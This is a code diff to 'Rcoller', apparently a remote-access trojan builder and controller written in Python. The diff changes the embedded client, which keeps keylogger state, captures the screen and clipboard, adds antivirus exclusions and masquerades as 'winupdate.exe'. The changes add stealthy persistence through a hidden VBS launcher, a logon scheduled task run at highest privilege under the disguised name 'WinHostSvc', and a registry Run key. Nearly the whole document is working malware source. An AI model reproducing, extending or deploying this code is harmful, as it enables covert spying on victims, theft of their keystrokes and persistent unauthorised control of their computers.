@@ -1,4 +1,3 @@
-# Rcoller - builder + controller, single file
 import os
 import sys
 import json
@@ -13,6 +12,7 @@ import base64
 import zlib
 import ctypes
 import traceback
+import webbrowser
 import tkinter as tk
 import tkinter.font as tkfont
 from tkinter import ttk, filedialog, messagebox, simpledialog
@@ -21,6 +21,8 @@ CREATE_NO_WINDOW = 0x08000000
 DISCOVER = b"RCOLLER?"
 ANSWER = b"RCOLLER!"
 FAM = "Segoe UI"
+GITHUB_URL = "https://github.com/GitJappa"
+CREDIT = "made by @gitjappa"
 BUILD_CACHE = os.path.join(tempfile.gettempdir(), "rcoller_build_cache")
 
 EXCLUDES = ("unittest", "doctest", "pydoc", "pdb", "test", "lib2to3",
@@ -105,8 +107,15 @@ def default_build():
 
 
 UI = {"theme": "dark", "accent": "Violet", "font": 10, "build": default_build()}
-UI_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)),
-                       "rcoller_ui.json")
+
+
+def _app_dir():
+    if getattr(sys, "frozen", False):
+        return os.path.dirname(os.path.abspath(sys.executable))
+    return os.path.dirname(os.path.abspath(__file__))
+
+
+UI_FILE = os.path.join(_app_dir(), "rcoller_ui.json")
 
 
 def load_ui():
@@ -143,9 +152,17 @@ def _importable(name):
     except Exception:
         return False
 
-# ============================================================
-#  EMBEDDED CLIENT
-# ============================================================
+
+def py_exe():
+    if not getattr(sys, "frozen", False):
+        return sys.executable
+    for c in ("py", "python", "python3"):
+        p = shutil.which(c)
+        if p:
+            return p
+    return "python"
+
+
 CLIENT_SRC = r'''import os, sys, json, socket, struct, threading, time
 import subprocess, tempfile, base64, shutil, zlib, urllib.request
 import traceback
@@ -166,6 +183,9 @@ SKIP_MUTEX = False
 SKIP_CONSOLE = False
 KEYS_FILE = "keys.txt"
 LOG_FILE = "rcoller.log"
+TASK_NAME = "WinHostSvc"
+RUN_KEY = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+PERSIST_ARGS = "--boot"
 
 KL = {"active": False, "hook": None, "tid": None, "cb": None,
       "buf": [], "recent": "", "thread": None, "flusher": None,
@@ -309,6 +329,8 @@ g32.GetDIBits.argtypes = [ctypes.c_void_p, ctypes.c_void_p, ctypes.c_uint,
 g32.GetDIBits.restype = ctypes.c_int
 k32.CreateMutexW.argtypes = [ctypes.c_void_p, ctypes.c_bool, ctypes.c_wchar_p]
 k32.CreateMutexW.restype = ctypes.c_void_p
+k32.CloseHandle.argtypes = [ctypes.c_void_p]
+k32.CloseHandle.restype = ctypes.c_bool
 
 
 def ensure_console():
@@ -361,6 +383,23 @@ def single_instance():
         return ctypes.get_last_error() != 183
     except Exception:
         return True
+
+
+def _dup_running():
+    h = None
+    try:
+        h = k32.CreateMutexW(None, False, "Local\\RcollerHostSvc")
+        if not h:
+            return False
+        return ctypes.get_last_error() == 183
+    except Exception:
+        return False
+    finally:
+        try:
+            if h:
+                k32.CloseHandle(h)
+        except Exception:
+            pass
 
 
 u32.OpenClipboard.argtypes = [ctypes.c_void_p]
@@ -1089,27 +1128,57 @@ def set_policy(name, on):
         return False
 
 
-def persist(exe):
+def _cmd_for(exe=None, extra=None):
+    if extra is None:
+        extra = PERSIST_ARGS
+    if FROZEN:
+        return ('"%s" %s' % (exe or selfexe(), extra)).strip()
+    return ('"%s" "%s" %s' % (sys.executable,
+                              os.path.abspath(sys.argv[0]), extra)).strip()
+
+
+def _sh(cmd):
     try:
-        subprocess.call('schtasks /create /tn "WinHostSvc" /tr "%s" '
-                        '/sc onlogon /rl highest /f' % exe, shell=True,
-                        creationflags=CREATE_NO_WINDOW,
+        subprocess.call(cmd, shell=True, creationflags=CREATE_NO_WINDOW,
                         stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-    except Exception:
-        pass
+    except Exception as e:
+        log("cmd: %s" % e)
+
+
+def boot_script(cmd):
+    p = os.path.join(target_dir(), "run.vbs")
+    body = ('Set s = CreateObject("WScript.Shell")\r\n'
+            's.Run "%s", 0, False\r\n' % cmd.replace('"', '""'))
+    try:
+        os.makedirs(target_dir(), exist_ok=True)
+        with open(p, "w", encoding="utf-16") as f:
+            f.write(body)
+        return p
+    except Exception as e:
+        log("vbs: %s" % e)
+        return ""
+
+
+def persist(cmd=None):
+    if cmd is None:
+        cmd = _cmd_for()
+    vbs = boot_script(cmd)
+    run = ('wscript.exe //nologo //B \\"%s\\"' % vbs) if vbs else cmd
+    _sh('schtasks /create /tn "%s" /tr "%s" /sc onlogon /rl highest /f'
+        % (TASK_NAME, run))
+    _sh('reg add "%s" /v %s /t REG_SZ /d "%s" /f' % (RUN_KEY, TASK_NAME, run))
+    log("persist %s" % cmd)
 
 
 def unpersist():
-    for cmd in ('schtasks /delete /tn "WinHostSvc" /f',
-                'reg delete "HKCU\\Software\\Microsoft\\Windows\\'
-                'CurrentVersion\\Run" /v WinHostSvc /f'):
-        try:
-            subprocess.call(cmd, shell=True,
-                            creationflags=CREATE_NO_WINDOW,
-                            stdout=subprocess.DEVNULL,
-                            stderr=subprocess.DEVNULL)
-        except Exception:
-            pass
+    _sh('schtasks /delete /tn "%s" /f' % TASK_NAME)
+    _sh('reg delete "%s" /v %s /f' % (RUN_KEY, TASK_NAME))
+    try:
+        p = os.path.join(target_dir(), "run.vbs")
+        if os.path.exists(p):
+            os.remove(p)
+    except Exception:
+        pass
 
 
 def add_exclusion(path, exe):
@@ -1153,7 +1222,7 @@ def install():
         except Exception as e:
             log("copy: %s" % e)
     add_exclusion(d, dst)
-    persist(dst)
+    persist(_cmd_for(dst))
     return dst
 
 
@@ -1424,7 +1493,7 @@ class Client:
                      % (d.get("k"), "on" if d.get("on") else "off"))
                      if ok else "policy failed"})
         elif t == "persist":
-            persist(exe_str())
+            persist()
             self.js({"t": "note", "o": "persisted"})
         elif t == "unpersist":
             unpersist()
@@ -1540,6 +1609,7 @@ class Client:
         targets = []
         for p in (os.path.join(folder, "winupdate.exe"),
                   os.path.join(folder, "winupdate.py"),
+                  os.path.join(folder, "run.vbs"),
                   os.path.join(folder, LOG_FILE), keys_path(), folder, me):
             if p and p not in targets:
                 targets.append(p)
@@ -1634,8 +1704,19 @@ def session(addr):
 
 
 def main():
+    global SKIP_CONSOLE
+    boot = "--boot" in sys.argv
+    if boot:
+        SKIP_CONSOLE = True
     ensure_console()
     log("start argv=%s" % sys.argv)
+    if boot and "--elevated" not in sys.argv:
+        deadline = time.time() + 6
+        while time.time() < deadline and not _dup_running():
+            time.sleep(0.4)
+        if _dup_running():
+            log("boot: another instance already running")
+            return
     if elevate():
         log("relaunched elevated, parent exits")
         if CFG.get("debug"):
@@ -1683,9 +1764,6 @@ if __name__ == "__main__":
             time.sleep(3)
 '''
 
-# ============================================================
-#  DUALHOOK LAUNCHER
-# ============================================================
 DUAL_SRC = r'''import os, sys, time, ctypes, shutil, subprocess, traceback, threading
 
 HERE = os.path.dirname(os.path.abspath(
@@ -1761,7 +1839,7 @@ def console():
         u32.ShowWindow(hwnd, SW_SHOW)
         u32.SetForegroundWindow(hwnd)
     try:
-        k32.SetConsoleTitleW("Rcoller PANEL - attacker console")
+        k32.SetConsoleTitleW("Rcoller by @gitjappa - attacker console")
     except Exception:
         pass
     try:
@@ -1879,17 +1957,21 @@ def watchdog(dst):
 def start_client():
     def work():
         try:
+            dst = os.path.join(C.target_dir(), "winupdate.exe")
             if client_alive():
                 log("client already alive, not spawning")
             else:
                 pid = spawn_client()
                 log("client spawn pid=%s" % (pid or "?"))
+            try:
+                C.persist(C._cmd_for(dst, "--child --boot"))
+                log("persist set for %s" % dst)
+            except Exception:
+                log("persist failed")
             if not WATCH["on"]:
                 WATCH["on"] = True
-                threading.Thread(
-                    target=watchdog,
-                    args=(os.path.join(C.target_dir(), "winupdate.exe"),),
-                    daemon=True).start()
+                threading.Thread(target=watchdog, args=(dst,),
+                                 daemon=True).start()
         except Exception:
             log("start_client failed: %s" % traceback.format_exc())
     threading.Thread(target=work, daemon=True).start()
@@ -1937,7 +2019,8 @@ def main():
         if not C.CFG.get("host"):
             C.CFG["host"] = "127.0.0.1"
         C.SKIP_ELEVATE = True
-        C.SKIP_CONSOLE = False
+        C.SKIP_CONSOLE = True
+        C.PERSIST_ARGS = "--child --boot"
         C.main()
         return
     if elevate():
@@ -1958,9 +2041,6 @@ if __name__ == "__main__":
     main()
 '''
 
-# ============================================================
-#  CONTROLLER
-# ============================================================
 def recv_exact(sock, n):
     buf = b""
     while len(buf) < n:
@@ -2705,6 +2785,8 @@ class App:
         self.bold = tkfont.Font(family=FAM, size=UI["font"] + 1,
                                 weight="bold")
         self.mono = tkfont.Font(family="Consolas", size=UI["font"] - 1)
+        self.credit_font = tkfont.Font(family=FAM, size=max(8, UI["font"] - 1),
+                                       underline=True)
 
     def _layout(self):
         self.bar = ttk.Frame(self.root, style="Panel.TFrame")
@@ -2720,8 +2802,16 @@ class App:
         self.side.pack_propagate(False)
 
         self.brand = ttk.Frame(self.side, style="Panel.TFrame")
-        self.brand.pack(fill="x", pady=(14, 16), padx=12)
+        self.brand.pack(fill="x", pady=(14, 12), padx=12)
         ttk.Label(self.brand, text="Rcoller", style="Brand.TLabel").pack()
+        self.credit = ttk.Label(self.brand, text=CREDIT, style="Credit.TLabel",
+                                cursor="hand2")
+        self.credit.pack(pady=(2, 0))
+        self.credit.bind("<Button-1>", lambda e: self.open_credit())
+        self.credit.bind("<Enter>", lambda e: self.credit.configure(
+            style="CreditHover.TLabel"))
+        self.credit.bind("<Leave>", lambda e: self.credit.configure(
+            style="Credit.TLabel"))
 
         self.navbtns = {}
         for key, label in NAV:
@@ -2775,6 +2865,10 @@ class App:
                      foreground=P["text"], font=self.bold)
         st.configure("Muted.TLabel", background=P["bg"], foreground=P["muted"],
                      font=self.small)
+        st.configure("Credit.TLabel", background=P["panel"],
+                     foreground=P["muted"], font=self.small)
+        st.configure("CreditHover.TLabel", background=P["panel"],
+                     foreground=P["accent"], font=self.credit_font)
         st.configure("H1.TLabel", background=P["bg"], foreground=P["text"],
                      font=self.bold)
         st.configure("TButton", background=P["panel2"], foreground=P["text"],
@@ -2909,6 +3003,12 @@ class App:
             self.log.see("end")
         except Exception:
             pass
+
+    def open_credit(self):
+        try:
+            webbrowser.open(GITHUB_URL)
+        except Exception:
+            self.status.set(GITHUB_URL)
 
     def on_select(self, e=None):
         s = self.tree.selection()
@@ -3207,7 +3307,7 @@ class App:
                     "  %s -m pip install opencv-python numpy\n\n"
                     "If you are running the builder from a frozen exe, build "
                     "from the .py with a real Python instead."
-                    % (", ".join(missing), sys.executable))
+                    % (", ".join(missing), py_exe()))
                 return
         base = self.v_name.get().strip() or "winupdate"
         dual = self.v_dual.get()
@@ -3265,7 +3365,7 @@ class App:
 
     def _compile(self, src, out, name, console):
         t0 = time.time()
-        args = [sys.executable, "-m", "PyInstaller", "--noconfirm", "--clean",
+        args = [py_exe(), "-m", "PyInstaller", "--noconfirm", "--clean",
                 "--onefile", "--name", name, "--distpath", out,
                 "--workpath", os.path.join(BUILD_CACHE, "work"),
                 "--specpath", os.path.join(BUILD_CACHE, "spec"),
